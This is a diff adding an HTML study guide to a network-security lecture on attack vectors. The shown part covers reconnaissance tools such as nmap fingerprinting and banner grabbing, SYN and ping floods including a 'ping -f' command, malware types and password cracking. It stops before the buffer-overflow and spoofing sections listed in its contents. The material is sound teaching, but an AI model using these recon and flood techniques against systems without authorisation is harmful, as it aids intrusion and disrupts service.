@@ -1,0 +1,1086 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Network Attack Vectors</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/KaTeX/0.16.9/katex.min.css">
+<script defer src="https://cdnjs.cloudflare.com/ajax/libs/KaTeX/0.16.9/katex.min.js"></script>
+<script defer src="https://cdnjs.cloudflare.com/ajax/libs/KaTeX/0.16.9/contrib/auto-render.min.js"></script>
+<style>
+:root{
+  --bg:#fbfaf7; --surface:#ffffff; --surface2:#f2f0ea; --text:#1d1d1b; --muted:#5f5d57; --line:#d9d6cd;
+  --accent:#1f5fae; --accent-soft:#e3edf9; --accent2:#a3431f; --accent2-soft:#f8e8e0;
+  --ok:#2c7a3f; --ok-soft:#e2f2e6; --warn:#9a6a00; --warn-soft:#fbf1d6;
+  --t:#1f5fae; --l:#2c7a3f; --v:#a3431f;
+  --code-bg:#f4f2ec;
+}
+@media (prefers-color-scheme: dark){
+  :root:not([data-theme="light"]){
+    --bg:#16171a; --surface:#1e2024; --surface2:#26292e; --text:#e8e6e1; --muted:#a3a09a; --line:#3a3d43;
+    --accent:#7fb0f0; --accent-soft:#1f2c3d; --accent2:#f0a17f; --accent2-soft:#3a251c;
+    --ok:#7fcf92; --ok-soft:#1c3123; --warn:#e8c46a; --warn-soft:#352c14;
+    --t:#7fb0f0; --l:#7fcf92; --v:#f0a17f;
+    --code-bg:#23252a;
+  }
+}
+:root[data-theme="dark"]{
+  --bg:#16171a; --surface:#1e2024; --surface2:#26292e; --text:#e8e6e1; --muted:#a3a09a; --line:#3a3d43;
+  --accent:#7fb0f0; --accent-soft:#1f2c3d; --accent2:#f0a17f; --accent2-soft:#3a251c;
+  --ok:#7fcf92; --ok-soft:#1c3123; --warn:#e8c46a; --warn-soft:#352c14;
+  --t:#7fb0f0; --l:#7fcf92; --v:#f0a17f;
+  --code-bg:#23252a;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);font:16px/1.65 system-ui,-apple-system,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif}
+.layout{display:grid;grid-template-columns:270px minmax(0,1fr);max-width:1280px;margin:0 auto}
+nav.toc{position:sticky;top:0;height:100vh;overflow:auto;padding:24px 16px 40px 20px;border-right:1px solid var(--line);font-size:13.5px}
+nav.toc h2{font-size:13px;text-transform:uppercase;letter-spacing:.08em;color:var(--muted);margin:0 0 8px}
+nav.toc ol{list-style:none;padding:0;margin:0}
+nav.toc li{margin:1px 0}
+nav.toc a{color:var(--text);text-decoration:none;display:block;padding:3px 8px;border-radius:6px}
+nav.toc a:hover{background:var(--surface2)}
+nav.toc .part{margin-top:14px;font-weight:600;color:var(--accent);font-size:12.5px;padding-left:8px}
+main{padding:32px 48px 80px;min-width:0}
+header.hero{border-bottom:1px solid var(--line);padding-bottom:20px;margin-bottom:12px}
+header.hero h1{font-size:34px;line-height:1.2;margin:0 0 8px}
+header.hero p{color:var(--muted);margin:4px 0}
+.themebtn{float:right;background:var(--surface2);color:var(--text);border:1px solid var(--line);border-radius:8px;padding:6px 10px;cursor:pointer;font:inherit;font-size:13px}
+h2.part-title{font-size:13px;letter-spacing:.1em;text-transform:uppercase;color:var(--accent);margin:56px 0 0;padding-top:12px;border-top:2px solid var(--accent)}
+section{scroll-margin-top:16px}
+section > h2{font-size:25px;margin:40px 0 6px;line-height:1.3}
+section h3{font-size:19px;margin:26px 0 6px}
+section h4{font-size:16px;margin:18px 0 4px}
+.pg{display:inline-block;font-size:12px;font-weight:500;color:var(--muted);background:var(--surface2);border:1px solid var(--line);border-radius:20px;padding:1px 9px;margin-left:8px;vertical-align:middle}
+p{margin:10px 0}
+ul,ol{padding-left:24px}
+li{margin:4px 0}
+code,kbd,pre{font-family:ui-monospace,"SF Mono",Menlo,Consolas,"Liberation Mono",monospace;font-size:.9em}
+code{background:var(--code-bg);padding:1px 5px;border-radius:4px}
+pre{background:var(--code-bg);border:1px solid var(--line);border-radius:8px;padding:12px 14px;overflow:auto;line-height:1.5}
+pre code{background:none;padding:0}
+.cmt{color:var(--muted)}
+.box{border:1px solid var(--line);background:var(--surface);border-radius:10px;padding:12px 16px;margin:14px 0}
+.box.slide{border-left:4px solid var(--accent)}
+.box.slide .lbl, .box.extra .lbl, .box.note .lbl, .box.exam .lbl{font-size:12px;font-weight:700;text-transform:uppercase;letter-spacing:.06em;display:block;margin-bottom:4px}
+.box.slide .lbl{color:var(--accent)}
+.box.extra{border-left:4px solid var(--ok);background:var(--ok-soft)}
+.box.extra .lbl{color:var(--ok)}
+.box.note{border-left:4px solid var(--warn);background:var(--warn-soft)}
+.box.note .lbl{color:var(--warn)}
+.box.exam{border-left:4px solid var(--accent2);background:var(--accent2-soft)}
+.box.exam .lbl{color:var(--accent2)}
+table{border-collapse:collapse;width:100%;margin:12px 0;font-size:14.5px;background:var(--surface)}
+th,td{border:1px solid var(--line);padding:7px 10px;text-align:left;vertical-align:top}
+th{background:var(--surface2);font-weight:600}
+.tablewrap{overflow-x:auto}
+figure{margin:18px 0;background:var(--surface);border:1px solid var(--line);border-radius:10px;padding:12px}
+figcaption{font-size:13.5px;color:var(--muted);margin-top:8px}
+svg{max-width:100%;height:auto;display:block;margin:0 auto}
+svg text{fill:var(--text);font-family:system-ui,-apple-system,"Segoe UI",Roboto,sans-serif}
+svg .muted{fill:var(--muted)}
+svg .hl{fill:var(--accent);font-weight:700}
+svg .halo{paint-order:stroke;stroke:var(--surface);stroke-width:5px;stroke-linejoin:round}
+svg .ln{stroke:var(--line);stroke-width:1.5;fill:none}
+svg .lnd{stroke:var(--muted);stroke-width:1.5;fill:none}
+svg .lnhl{stroke:var(--accent);stroke-width:3;fill:none}
+svg .bx{fill:var(--surface2);stroke:var(--muted);stroke-width:1.2}
+svg .bxa{fill:var(--accent-soft);stroke:var(--accent);stroke-width:1.5}
+svg .bxo{fill:var(--accent2-soft);stroke:var(--accent2);stroke-width:1.5}
+svg .bxg{fill:var(--ok-soft);stroke:var(--ok);stroke-width:1.5}
+svg .arr{stroke:var(--accent);stroke-width:2;fill:none}
+svg .arr2{stroke:var(--accent2);stroke-width:2;fill:none}
+svg .arrhead{fill:var(--accent)}
+svg .arrhead2{fill:var(--accent2)}
+svg .thr{stroke:var(--accent2);stroke-width:1.8;stroke-dasharray:6 4;fill:none}
+svg .curve{stroke:var(--accent);stroke-width:2.5;fill:none}
+.pdu{display:flex;flex-wrap:wrap;gap:0;margin:8px 0 4px}
+.pdu div{border:1px solid var(--ok);background:var(--ok-soft);padding:6px 8px;font-size:13px;text-align:center;min-width:64px;flex:1 1 auto}
+.pdu div b{display:block;font-size:12px;color:var(--muted);font-weight:500}
+.pdu .hdr{background:var(--accent-soft);border-color:var(--accent)}
+.bytes{display:flex;flex-wrap:wrap;gap:4px;margin:10px 0}
+.byte{border:2px solid;border-radius:6px;min-width:46px;text-align:center;padding:4px 6px;font-family:ui-monospace,Menlo,Consolas,monospace;font-size:14px;line-height:1.2;background:var(--surface)}
+.byte small{display:block;font-family:system-ui,sans-serif;font-size:10.5px;color:var(--muted)}
+.byte.T{border-color:var(--t)} .byte.L{border-color:var(--l)} .byte.V{border-color:var(--v)}
+.legend span{display:inline-block;margin-right:14px;font-size:13px}
+.legend i{display:inline-block;width:12px;height:12px;border-radius:3px;margin-right:5px;vertical-align:-1px}
+.mem{display:inline-block;margin:6px 18px 6px 0;vertical-align:top}
+.mem table{width:auto;font-family:ui-monospace,Menlo,Consolas,monospace;font-size:13.5px}
+.spectrum{display:grid;grid-template-columns:28px 1fr;gap:0 12px;margin:12px 0}
+.spectrum .bar{border-radius:14px;background:linear-gradient(var(--ok-soft),var(--accent2-soft));border:1px solid var(--line)}
+.spectrum ol{margin:0;padding-left:20px}
+.calc{border:1px solid var(--line);background:var(--surface);border-radius:10px;padding:14px 16px;margin:16px 0}
+.calc h4{margin:0 0 8px}
+.calc label{font-size:14px;margin-right:12px;display:inline-block;margin-bottom:6px}
+.calc input,.calc select{font:inherit;font-size:14px;padding:5px 8px;border:1px solid var(--line);border-radius:6px;background:var(--bg);color:var(--text);max-width:100%}
+.calc input[type=text]{width:260px}
+.calc input[type=number]{width:110px}
+.calc .out{font-size:14.5px;margin-top:8px}
+.err{color:var(--accent2);font-size:14px}
+details{border:1px solid var(--line);border-radius:8px;background:var(--surface);padding:8px 12px;margin:8px 0}
+details summary{cursor:pointer;font-weight:600}
+details[open] summary{margin-bottom:6px}
+.grid2{display:grid;grid-template-columns:1fr 1fr;gap:14px}
+.kv{display:grid;grid-template-columns:max-content 1fr;gap:4px 14px;font-size:15px}
+.kv b{color:var(--accent)}
+.tag{display:inline-block;font-size:12px;padding:0 7px;border-radius:10px;background:var(--accent-soft);color:var(--accent);font-weight:600}
+@media (max-width:900px){
+  .layout{grid-template-columns:1fr}
+  nav.toc{position:static;height:auto;border-right:none;border-bottom:1px solid var(--line);padding:16px}
+  main{padding:20px 16px 60px}
+  .grid2{grid-template-columns:1fr}
+  header.hero h1{font-size:27px}
+  .calc input[type=text]{width:100%}
+}
+</style>
+<style>
+.memtbl{width:auto;font-family:ui-monospace,Menlo,Consolas,monospace;font-size:13.5px;text-align:center}
+.memtbl th,.memtbl td{padding:4px 7px;text-align:center;min-width:26px}
+.memtbl td.ca{background:var(--ok-soft)}
+.memtbl td.cb{background:var(--accent-soft)}
+.memtbl td.cc{background:var(--surface2)}
+.memtbl td.pad{color:var(--muted)}
+.memtbl td.w{font-weight:700;box-shadow:inset 0 0 0 2px var(--accent)}
+.memtbl td.ovf{background:var(--accent2-soft);color:var(--accent2);font-weight:700;box-shadow:inset 0 0 0 2px var(--accent2)}
+.term{background:#2b0f22;color:#f3eee9;border-radius:8px;padding:12px 14px;font-family:ui-monospace,Menlo,Consolas,monospace;font-size:13.5px;line-height:1.5;overflow:auto;white-space:pre}
+.term .pr{color:#8ae234}.term .hl2{color:#ff6b6b;font-weight:700}
+.btnrow button{font:inherit;font-size:13px;background:var(--surface2);color:var(--text);border:1px solid var(--line);border-radius:6px;padding:4px 9px;margin:0 6px 6px 0;cursor:pointer}
+.btnrow button:hover{border-color:var(--accent)}
+.sw{display:inline-block;width:12px;height:12px;border-radius:3px;vertical-align:-1px;margin-right:4px;border:1px solid var(--line)}
+</style>
+</head>
+<body>
+<div class="layout">
+<nav class="toc" aria-label="Contents">
+  <h2>Contents</h2>
+  <ol>
+    <li><a href="#intro">0. About this deck</a></li>
+    <li class="part">Part A — Classes of attacks</li>
+    <li><a href="#classes">1. Three classes of attacks</a></li>
+    <li><a href="#recon">2. Reconnaissance</a></li>
+    <li><a href="#access">3. Access</a></li>
+    <li><a href="#dos">4. Denial of Service</a></li>
+    <li class="part">Part B — Malware &amp; passwords</li>
+    <li><a href="#malware">5. Viruses, worms, Trojans</a></li>
+    <li><a href="#pw">6. Password cracking</a></li>
+    <li class="part">Part C — Buffer overflow</li>
+    <li><a href="#bo">7. Buffer overflow: the idea</a></li>
+    <li><a href="#stackheap">8. Stack vs heap</a></li>
+    <li><a href="#r1">9. Recipe 1/4: careless code</a></li>
+    <li><a href="#r2">10. Recipe 2/4: compile &amp; run</a></li>
+    <li><a href="#r3">11. Recipe 3/4: printing addresses</a></li>
+    <li><a href="#r4">12. Recipe 4/4: memory before/after</a></li>
+    <li><a href="#sim">13. Try it: overflow simulator</a></li>
+    <li><a href="#exploit">14. From overflow to code injection</a></li>
+    <li class="part">Part D — Spoofing &amp; MITM</li>
+    <li><a href="#av3">15. Attack vectors (3/X)</a></li>
+    <li><a href="#ip1">16. IP spoofing (1/2)</a></li>
+    <li><a href="#ip2">17. IP spoofing (2/2)</a></li>
+    <li><a href="#diag">18. Network diagram: A, B, C</a></li>
+    <li><a href="#arp1">19. ARP spoofing (1/2)</a></li>
+    <li><a href="#arp2">20. ARP spoofing (2/2)</a></li>
+    <li><a href="#mitm">21. Man-in-the-middle</a></li>
+    <li class="part">Part E — Wrap-up</li>
+    <li><a href="#summary">22. Intermediate summary</a></li>
+    <li><a href="#other">23. Many other attacks</a></li>
+    <li><a href="#done">24. Done! Countermeasures</a></li>
+    <li><a href="#quiz">25. Self-test</a></li>
+  </ol>
+</nav>
+
+<main>
+<header class="hero">
+  <button class="themebtn" id="themebtn" type="button">Toggle theme</button>
+  <h1>Chapter 8 — Network Security: Attack Vectors, explained</h1>
+  <p>A slide-by-slide walkthrough of <code>Security_Attack-Vectors.pdf</code> (20 pages, Kotaro Kataoka). All 20 pages are covered.</p>
+  <p>Each section has a <span class="pg">p. N</span> tag giving the PDF page it explains. Blue boxes restate what the slide says. <span style="color:var(--ok);font-weight:600">Green "Beyond the slide"</span> boxes add background you need to understand it. <span style="color:var(--warn);font-weight:600">Yellow</span> boxes point out typos, errors or traps in the slides.</p>
+</header>
+
+<!-- ============ 0 ============ -->
+<section id="intro">
+<h2>0. About this deck <span class="pg">p. 1–3</span></h2>
+<p><b>Page 1</b> is the title slide: <em>Network Security</em>, by Kotaro Kataoka. <b>Page 2</b> is the outline. The lecture has two parts:</p>
+<div class="box slide"><span class="lbl">Slide: outline</span>
+<ul><li>Attacking Vectors</li><li>Examples</li></ul></div>
+<p><b>Page 3</b> is a section divider titled <em>"Various Attacks"</em>.</p>
+<p>An <b>attack vector</b> is the route or method an attacker uses to get into a system or harm it, such as a malicious program, a guessed password, an overflowing buffer or a forged packet. The deck first sorts attacks into three broad <em>classes</em> (what the attacker is trying to do). It then lists concrete <em>vectors</em> (how they do it). Two vectors get worked examples: a buffer overflow in C, and IP/ARP spoofing.</p>
+<div class="box extra"><span class="lbl">Beyond the slide: the CIA triad</span>
+<p>Security goals are usually stated as <b>Confidentiality</b> (only authorised parties can read data), <b>Integrity</b> (data is not altered without detection) and <b>Availability</b> (the service works when legitimate users need it). Each attack in this deck breaks one or more of these. Keeping this in mind makes the "classes of attacks" slide easier to follow:</p>
+<ul>
+<li>Reconnaissance mostly leaks information, which hurts <b>confidentiality</b>. It also prepares later attacks.</li>
+<li>Access attacks hurt <b>confidentiality</b> (reading secrets) and <b>integrity</b> (changing data or the system).</li>
+<li>Denial of Service hurts <b>availability</b>.</li>
+</ul></div>
+</section>
+
+<!-- ============ PART A ============ -->
+<h2 class="part-title">Part A — Classes of attacks</h2>
+
+<section id="classes">
+<h2>1. The three classes of attacks <span class="pg">p. 4</span></h2>
+<div class="box slide"><span class="lbl">Slide: classes of attacks</span>
+<ul>
+<li><b>Reconnaissance</b>
+ <ul><li>First process of intrusion</li>
+ <li>Involve unauthorized discovery and mapping of systems, services or vulnerabilities</li>
+ <li>Tools: ping, telnet, nslookup, finger, sniffer, nmap, tcpdump</li></ul></li>
+<li><b>Access</b>
+ <ul><li>Unauthorized data manipulation for system access or privilege escalation on a victim host</li>
+ <li>Exploiting passwords, accessing confidential information, exploiting poorly configured or unmanaged services</li></ul></li>
+<li><b>Denial of Service</b>
+ <ul><li>Intentionally blocking, degrading, disabling or corrupting network, system or services</li>
+ <li>Impeding the availability of their resource to the authorized user by crashing the system or slowing it down to the point where it is [un]usable</li>
+ <li>TCP SYN floods, ping floods, buffer overflow</li></ul></li>
+</ul></div>
+<p>These three classes often follow each other as stages of one intrusion. The attacker first <b>scouts</b> (reconnaissance), then <b>gets in</b> (access). After that they either quietly exploit the access or <b>break things</b> (DoS). A DoS attack can also be launched alone, without any access at all.</p>
+
+<figure>
+<svg viewBox="0 0 720 150" role="img" aria-label="Recon leads to access; recon or access can lead to denial of service">
+<defs><marker id="mA" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead"/></marker></defs>
+<rect x="20" y="40" width="190" height="70" rx="10" class="bxa"/>
+<text x="115" y="70" text-anchor="middle" font-weight="700">Reconnaissance</text>
+<text x="115" y="92" text-anchor="middle" font-size="12" class="muted">map hosts, ports, versions</text>
+<rect x="265" y="40" width="190" height="70" rx="10" class="bxg"/>
+<text x="360" y="70" text-anchor="middle" font-weight="700">Access</text>
+<text x="360" y="92" text-anchor="middle" font-size="12" class="muted">get in, escalate privilege</text>
+<rect x="510" y="40" width="190" height="70" rx="10" class="bxo"/>
+<text x="605" y="70" text-anchor="middle" font-weight="700">Denial of Service</text>
+<text x="605" y="92" text-anchor="middle" font-size="12" class="muted">crash or overload</text>
+<line x1="210" y1="75" x2="262" y2="75" class="arr" marker-end="url(#mA)"/>
+<line x1="455" y1="75" x2="507" y2="75" class="arr" marker-end="url(#mA)"/>
+<path d="M115 40 C115 22, 605 22, 605 37" class="arr" stroke-dasharray="5 4" marker-end="url(#mA)"/>
+<text x="360" y="13" text-anchor="middle" font-size="12" class="muted halo">DoS can also be launched directly, needing only recon (or nothing)</text>
+</svg>
+<figcaption>The three classes as stages of an attack.</figcaption>
+</figure>
+<div class="box note"><span class="lbl">Slide typos</span>
+"desabling" → <em>disabling</em>; "corruputing" → <em>corrupting</em>. Also, "slowing it down to the point where it is usable" should read <b>unusable</b>. The point of DoS is that the service becomes unusable for legitimate users.</div>
+</section>
+
+<section id="recon">
+<h2>2. Reconnaissance <span class="pg">p. 4</span></h2>
+<p><b>"First process of intrusion."</b> Before attacking, an attacker needs a map of the target: which IP addresses have live hosts, which ports are open, what software (and which version) is listening, and which user accounts exist. Reconnaissance is the <b>unauthorized discovery and mapping of systems, services, or vulnerabilities</b>. It is "unauthorized" because the owner never agreed to be scanned.</p>
+<p>Each tool on the slide reveals something different:</p>
+<div class="tablewrap"><table>
+<tr><th>Tool</th><th>What it does</th><th>What an attacker learns</th></tr>
+<tr><td><code>ping</code></td><td>Sends ICMP Echo Request and waits for Echo Reply.</td><td>Whether a host is alive, and its RTT. A <b>ping sweep</b> pings every address in a subnet (e.g. 192.168.0.1–254) to list the live hosts.</td></tr>
+<tr><td><code>telnet</code></td><td>Opens a raw TCP connection to any port, e.g. <code>telnet host 25</code>.</td><td>Whether that port is open, plus the <b>banner</b> the service prints on connect (e.g. "220 mail.example.com ESMTP Postfix 2.x"). This is <em>banner grabbing</em>, and the software name and version point to known vulnerabilities.</td></tr>
+<tr><td><code>nslookup</code></td><td>Queries DNS.</td><td>Hostnames ↔ IPs, mail servers (MX), name servers (NS). If the DNS server is misconfigured to allow zone transfers, the attacker can get the organisation's entire list of hosts.</td></tr>
+<tr><td><code>finger</code></td><td>Old Unix user-information service (TCP port 79).</td><td>Login names, real names, who is logged in, and last login times. These are exactly the usernames needed for password guessing.</td></tr>
+<tr><td>sniffer</td><td>Puts the network card in <em>promiscuous mode</em> and captures every frame it sees (e.g. Wireshark).</td><td>Who talks to whom and over which protocols. It also captures <b>plaintext credentials</b> from unencrypted protocols such as telnet, FTP and HTTP.</td></tr>
+<tr><td><code>nmap</code></td><td>Network scanner.</td><td>Live hosts, open/closed/filtered ports, service versions (<code>-sV</code>), and a guess of the OS from how the TCP/IP stack behaves (<code>-O</code>, "OS fingerprinting").</td></tr>
+<tr><td><code>tcpdump</code></td><td>Command-line packet capture, i.e. a sniffer.</td><td>Same as a sniffer. It can be filtered, e.g. <code>tcpdump -i eth0 port 80</code>.</td></tr>
+</table></div>
+<div class="box extra"><span class="lbl">Beyond the slide: active vs passive recon</span>
+<ul>
+<li><b>Active</b> reconnaissance (ping, nmap, telnet banner grabbing) sends packets to the target. It is faster, but it can be <em>detected</em>: an IDS will notice one source touching hundreds of ports.</li>
+<li><b>Passive</b> reconnaissance (sniffing, public DNS, search engines, social media) sends nothing unusual to the target, so it is almost impossible to detect.</li>
+</ul>
+<p>All of these are ordinary admin tools; network administrators use them every day. What makes the use an attack is <b>doing it without authorisation</b>.</p></div>
+</section>
+
+<section id="access">
+<h2>3. Access attacks <span class="pg">p. 4</span></h2>
+<p>An access attack is <b>unauthorized data manipulation to gain system access or escalate privilege on a victim host</b>. There are two goals here:</p>
+<ul>
+<li><b>Gaining access</b>: getting any foothold at all, e.g. logging in as some user or getting a shell through a vulnerable service.</li>
+<li><b>Privilege escalation</b>: turning a low-privilege foothold (an ordinary user, or the <code>www-data</code> account a web server runs as) into a high-privilege one (<code>root</code>/Administrator). Root can read every file, install backdoors and erase logs.</li>
+</ul>
+<p>The slide names three typical ways in:</p>
+<ol>
+<li><b>Exploiting passwords</b>: guessed, cracked, sniffed, reused or default passwords (see §6).</li>
+<li><b>Accessing confidential information</b>: reading files, databases or traffic that should have been protected.</li>
+<li><b>Exploiting poorly configured or unmanaged services</b>: e.g. a database left open to the Internet with no password, an unpatched server, default admin accounts, or a forgotten test machine nobody maintains. "Unmanaged" means no one patches or monitors it, so old vulnerabilities stay open.</li>
+</ol>
+</section>
+
+<section id="dos">
+<h2>4. Denial of Service (DoS) <span class="pg">p. 4</span></h2>
+<p>A DoS attack <b>intentionally blocks, degrades, disables or corrupts</b> a network, system or service. The goal is to <b>deny availability to authorized users</b>, either by <em>crashing</em> the system or by <em>slowing it down until it is unusable</em>. The attacker usually does not need to log in at all.</p>
+<h3>The three examples on the slide</h3>
+<h4>(a) TCP SYN flood</h4>
+<p>Recall the TCP three-way handshake: client → <code>SYN</code>, server → <code>SYN-ACK</code>, client → <code>ACK</code>. When a SYN arrives, the server creates a <b>half-open connection</b> entry and waits for the final ACK. In a SYN flood, the attacker sends thousands of SYNs, usually with <b>spoofed</b> (fake) source addresses (see §16), and never sends the ACK. The server's backlog of half-open connections fills up, so new SYNs from real clients are dropped. The server's CPU and bandwidth may be fine, but it has run out of connection slots.</p>
+<figure>
+<svg viewBox="0 0 720 210" role="img" aria-label="SYN flood: attacker sends SYNs, server replies SYN-ACK to spoofed addresses and waits; backlog fills">
+<defs><marker id="mS" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead2"/></marker>
+<marker id="mS2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead"/></marker></defs>
+<rect x="20" y="70" width="130" height="60" rx="8" class="bxo"/><text x="85" y="105" text-anchor="middle" font-weight="700">Attacker</text>
+<rect x="420" y="40" width="150" height="130" rx="8" class="bxa"/><text x="495" y="62" text-anchor="middle" font-weight="700">Server</text>
+<text x="495" y="82" text-anchor="middle" font-size="12">backlog (half-open):</text>
+<rect x="440" y="90" width="110" height="14" class="bxo"/><rect x="440" y="106" width="110" height="14" class="bxo"/><rect x="440" y="122" width="110" height="14" class="bxo"/><rect x="440" y="138" width="110" height="14" class="bxo"/>
+<text x="495" y="164" text-anchor="middle" font-size="11" class="muted">FULL</text>
+<line x1="150" y1="85" x2="417" y2="85" class="arr2" marker-end="url(#mS)"/>
+<line x1="150" y1="100" x2="417" y2="100" class="arr2" marker-end="url(#mS)"/>
+<line x1="150" y1="115" x2="417" y2="115" class="arr2" marker-end="url(#mS)"/>
+<text x="285" y="76" text-anchor="middle" font-size="12" class="halo">SYN, SYN, SYN … (fake sources)</text>
+<line x1="570" y1="100" x2="690" y2="100" class="arr" marker-end="url(#mS2)"/>
+<text x="630" y="90" text-anchor="middle" font-size="12">SYN-ACK</text>
+<text x="630" y="122" text-anchor="middle" font-size="11" class="muted">→ fake addresses,</text>
+<text x="630" y="136" text-anchor="middle" font-size="11" class="muted">ACK never comes</text>
+<rect x="170" y="160" width="140" height="36" rx="8" class="bxg"/><text x="240" y="183" text-anchor="middle" font-size="13">Real client</text>
+<line x1="310" y1="178" x2="417" y2="160" class="arr" marker-end="url(#mS2)"/>
+<text x="365" y="200" text-anchor="middle" font-size="12" class="hl">SYN dropped ✗</text>
+</svg>
+<figcaption>SYN flood: every fake SYN takes up a slot that is held until it times out.</figcaption>
+</figure>
+<h4>(b) Ping flood</h4>
+<p>The attacker sends ICMP Echo Requests as fast as possible (e.g. <code>ping -f</code>). The victim spends bandwidth and CPU receiving them and sending Echo Replies. If the attacker has more bandwidth than the victim, the victim's link fills up and legitimate traffic is lost. A related variant is the <em>Smurf attack</em>: the attacker sends pings to a <b>broadcast</b> address with the victim's IP as the forged source, so every host on that network replies to the victim at once. This combines spoofing with amplification (§18).</p>
+<h4>(c) Buffer overflow</h4>
+<p>If a service writes past the end of a buffer (Part C), the overwritten memory often makes the program <b>crash</b>, and a crashed service is unavailable, which is a DoS. A carefully built overflow can do more than crash the program: it can <b>run the attacker's code</b>. That makes it an <em>access</em> attack as well, so buffer overflow belongs to both classes.</p>
+<div class="box extra"><span class="lbl">Beyond the slide: DDoS</span>
+A <b>Distributed</b> DoS uses thousands of compromised machines (a <em>botnet</em>, often built with the worms and Trojans from §5) to flood one victim together. No single source sends much traffic, so blocking one IP does not help, and the combined traffic can exceed what any single link can carry.</div>
+</section>
+
+<!-- ============ PART B ============ -->
+<h2 class="part-title">Part B — Attack vectors (1/X): malware and passwords</h2>
+
+<section id="malware">
+<h2>5. Viruses, worms and Trojans <span class="pg">p. 5</span></h2>
+<div class="box slide"><span class="lbl">Slide: Attack Vectors (1/X)</span>
+<ul>
+<li><b>Viruses</b>: malicious software program or piece of code that causes an unanticipated negative event; usually capable of causing damage to data or other programs on the infected system.</li>
+<li><b>Worms</b>: self-replicating malicious software program; capable of residing in the active memory of a system, self-duplicating and self-propagating to another computer over a network.</li>
+<li><b>Trojans</b>: malicious program that pretends to be a benign application; seems to be harmless, hiding a malicious activity such as a keystroke logger, without the knowledge of a user.</li>
+</ul></div>
+<p>"(1/X)" in the title just means "part 1 of several": the author did not fix the total number of slides.</p>
+
+<h3>Virus</h3>
+<p>A virus is <b>code that attaches itself to something else</b>: an executable, a document macro, or a disk's boot sector. It runs when its host runs, and the "unanticipated negative event" is its <em>payload</em>: deleting or corrupting files, damaging other programs, displaying messages and so on. The key property is that it <b>needs a host and needs a human to spread it</b>. Someone has to run the infected program or copy and share the infected file.</p>
+
+<h3>Worm</h3>
+<p>A worm is a <b>standalone</b> program that spreads <b>by itself over the network</b>. Each word on the slide matters:</p>
+<ul>
+<li><b>Self-replicating / self-duplicating</b>: it makes copies of itself.</li>
+<li><b>Residing in the active memory</b>: many worms live only in RAM inside a running (exploited) process and never write a file to disk, which makes them harder for file-scanning antivirus to find.</li>
+<li><b>Self-propagating over a network</b>: it scans for other machines with the same vulnerability (reconnaissance, done automatically) and exploits them (access, done automatically). No human action is needed.</li>
+</ul>
+<p>Because each infected host infects others, worms spread <em>exponentially</em>. The 2003 SQL Slammer worm infected most vulnerable hosts on the Internet within about 10 minutes. Even without a destructive payload, the scanning traffic alone can cause a DoS on networks.</p>
+<div class="box extra"><span class="lbl">Beyond the slide: links to the rest of the deck</span>
+The first famous Internet worm, the <b>Morris worm</b> (1988), spread partly through a <b>buffer overflow in <code>fingerd</code></b>, the server behind the <code>finger</code> tool listed under reconnaissance. It also used <b>password guessing</b>. One historical attack therefore used three items from this deck.</div>
+
+<h3>Trojan (Trojan horse)</h3>
+<p>Named after the wooden horse of Troy: it <b>looks harmless or useful</b> (a free game, a "cracked" app, a fake codec, an email attachment named <code>invoice.pdf.exe</code>) but carries a hidden malicious function. The slide's example, a <b>keystroke logger</b>, records everything the user types, including passwords and card numbers, and sends it to the attacker <b>without the user knowing</b>. Trojans <b>do not replicate</b>. They spread because users are tricked into installing them, which is social engineering.</p>
+
+<div class="tablewrap"><table>
+<tr><th></th><th>Virus</th><th>Worm</th><th>Trojan</th></tr>
+<tr><td>Standalone program?</td><td>No (attaches to a host)</td><td>Yes</td><td>Yes</td></tr>
+<tr><td>Self-replicates?</td><td>Yes (into other files)</td><td>Yes (onto other machines)</td><td>No</td></tr>
+<tr><td>How it spreads</td><td>User runs/shares infected file</td><td>Automatically over the network via a vulnerability</td><td>User is tricked into installing it</td></tr>
+<tr><td>Typical harm</td><td>Damage to data / programs</td><td>Fast spread, network congestion, payload</td><td>Spying (keylogger), backdoor</td></tr>
+</table></div>
+</section>
+
+<section id="pw">
+<h2>6. Password cracking <span class="pg">p. 5</span></h2>
+<div class="box slide"><span class="lbl">Slide</span>
+Password cracking is implemented using several methods including brute force attacks, Trojans, packet sniffers, social engineering (who is standing behind you?), generally repeated until identifying a valid user account and/or password.</div>
+<p>The four methods on the slide:</p>
+<ol>
+<li><b>Brute force</b>: try every possible password until one works. A common, faster variant is the <b>dictionary attack</b>, which tries common passwords and words first ("123456", "password", names, and those with digits appended).</li>
+<li><b>Trojans</b>: a keylogger (§5) simply records the password as the user types it, so nothing needs to be cracked.</li>
+<li><b>Packet sniffers</b>: protocols such as telnet, FTP, POP3 and plain HTTP send the password <b>in plaintext</b>. Anyone who can capture the traffic (§2, or by becoming the man-in-the-middle in §20) reads it directly.</li>
+<li><b>Social engineering</b>: tricking or watching people instead of attacking computers. <em>"Who is standing behind you?"</em> refers to <b>shoulder surfing</b>, i.e. watching someone type. Other forms include phishing emails and calls pretending to be IT support ("I need your password to fix your account").</li>
+</ol>
+<p><b>"Generally repeated until identifying a valid user account and/or password."</b> The attack is a loop: guess → test → repeat. Note the <em>and/or</em>: if usernames are already known (e.g. from <code>finger</code>), only the password has to be guessed. Otherwise both are guessed, so leaking usernames also matters.</p>
+
+<h3>Why length beats complexity: the size of the search space</h3>
+<p>With an alphabet of \(N\) characters and a length of \(L\), there are \(N^L\) possible passwords. At \(R\) guesses per second, the worst-case time is \(N^L / R\), and on average the attacker finds it halfway through, at \(N^L / 2R\).</p>
+<p>The guess rate \(R\) depends on <b>where</b> guessing happens:</p>
+<ul>
+<li><b>Online</b>: guessing against the live login prompt. This is slow (network round-trips) and can be rate-limited or locked out.</li>
+<li><b>Offline</b>: the attacker has stolen the file of password <em>hashes</em> and tests guesses on their own GPUs, possibly billions per second, with no lockout.</li>
+</ul>
